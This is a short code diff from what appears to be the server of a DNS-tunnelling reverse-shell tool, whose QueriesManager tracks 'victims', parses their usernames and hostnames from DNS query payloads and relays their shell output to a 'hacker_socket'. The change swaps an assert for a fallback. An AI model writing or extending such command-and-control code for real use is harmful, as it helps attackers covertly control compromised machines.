@@ -37,9 +37,12 @@ class QueriesManager:
                     )
                 elif not self.victims[host].hostname or not self.victims[host].username:
                     data = dnsquery.extractPayload().strip().split("\n")
-                    assert len(data) == 2
-                    self.victims[host].username = data[0]
-                    self.victims[host].hostname = data[1]
+                    if len(data) == 2:
+                        self.victims[host].username = data[0]
+                        self.victims[host].hostname = data[1]
+                    else:
+                        self.victims[host].username = ""
+                        self.victims[host].hostname = host
                 elif self.current_victim and host == self.current_victim.ip_adress:
                     self.hacker_socket.send(dnsquery.extractPayload().encode())
                     self.printShell()
